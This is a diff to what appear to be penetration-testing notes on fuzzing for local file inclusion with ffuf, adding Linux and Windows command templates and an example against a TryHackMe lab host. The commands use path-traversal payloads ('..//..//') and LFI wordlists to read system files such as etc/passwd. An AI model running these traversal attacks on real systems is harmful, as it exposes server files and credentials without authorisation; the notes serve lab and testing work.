@@ -38,8 +38,17 @@ ffuf -u 'http://<host>/<page>?<param>=<folder>/FUZZ' -w lfi-linux-full.txt -c -m
 Take the shortest hit, remove `etc/passwd`, and put `FUZZ` in its place:
 
 ```bash
+# Linux
+ffuf -u 'http://<host>/<page>?<param>=/<path>/<bypass>FUZZ' -w lfi-files-full.txt -c -ac
+
+# Windows
+ffuf -u 'http://<host>/<page>?<param>=FUZZ' -w /usr/share/wordlists/SecLists/Fuzzing/LFI/LFI-gracefulsecurity-windows.txt -c -ac
+
+# Link shows no path? Leave it out
 ffuf -u 'http://<host>/<page>?<param>=<bypass>FUZZ' -w lfi-files-full.txt -c -ac
-Example: http://mafialive.thm/test.php?view=/var/www/html/development_testing/..//..//..//..///FUZZ
+
+# Example
+ffuf -u 'http://mafialive.thm/test.php?view=/var/www/html/development_testing/..//..//..//..//FUZZ' -w lfi-files-full.txt -c -ac
 ```
 
 ## What to look at first
